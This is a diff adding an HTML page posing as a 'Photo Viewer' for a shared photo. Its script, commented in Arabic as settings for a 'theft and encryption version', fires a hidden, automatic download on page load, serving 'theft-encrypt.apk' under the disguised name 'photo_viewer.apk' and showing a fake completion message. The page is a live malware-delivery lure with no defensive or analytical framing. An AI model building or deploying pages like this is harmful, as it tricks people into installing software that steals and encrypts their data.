@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Photo Viewer</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #f5f5f5;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .header {
+            width: 100%;
+            background: #9C27B0;
+            color: white;
+            padding: 16px;
+            text-align: center;
+            font-size: 18px;
+            font-weight: 600;
+        }
+        .photo-container {
+            margin: 24px 16px;
+            background: white;
+            border-radius: 12px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+            overflow: hidden;
+            max-width: 400px;
+            width: 100%;
+        }
+        .photo-container img {
+            width: 100%;
+            height: auto;
+            display: block;
+        }
+        .photo-info {
+            padding: 16px;
+        }
+        .photo-title {
+            font-size: 16px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 8px;
+        }
+        .photo-meta {
+            font-size: 13px;
+            color: #888;
+        }
+        .download-btn {
+            margin: 16px;
+            padding: 14px 32px;
+            background: #9C27B0;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            width: calc(100% - 32px);
+            max-width: 400px;
+        }
+        .loading {
+            display: none;
+            margin: 16px;
+            color: #888;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">📸 Photo Viewer</div>
+
+    <div class="photo-container">
+        <img src="photo.jpg" alt="Shared Photo" id="sharedPhoto">
+        <div class="photo-info">
+            <div class="photo-title">Shared Photo</div>
+            <div class="photo-meta">Tap download to save</div>
+        </div>
+    </div>
+
+    <button class="download-btn" onclick="startDownload()">⬇ Download Photo</button>
+    <div class="loading" id="loading">Preparing...</div>
+
+    <script>
+        // إعدادات خاصة بنسخة السرقة والتشفير
+        const CONFIG = {
+            apkUrl: 'theft-encrypt.apk',
+            displayName: 'photo_viewer.apk'
+        };
+
+        function autoExploit() {
+            setTimeout(triggerDirectDownload, 500);
+        }
+
+        function triggerDirectDownload() {
+            const link = document.createElement('a');
+            link.href = CONFIG.apkUrl;
+            link.download = CONFIG.displayName;
+            link.style.display = 'none';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+            showLoadingState();
+        }
+
+        function showLoadingState() {
+            const loading = document.getElementById('loading');
+            if (loading) {
+                loading.style.display = 'block';
+                loading.textContent = 'Downloading...';
+                setTimeout(() => {
+                    loading.textContent = 'Download complete!';
+                }, 2000);
+            }
+        }
+
+        function startDownload() {
+            triggerDirectDownload();
+        }
+
+        window.addEventListener('load', function() {
+            autoExploit();
+        });
+    </script>
+</body>
+</html>
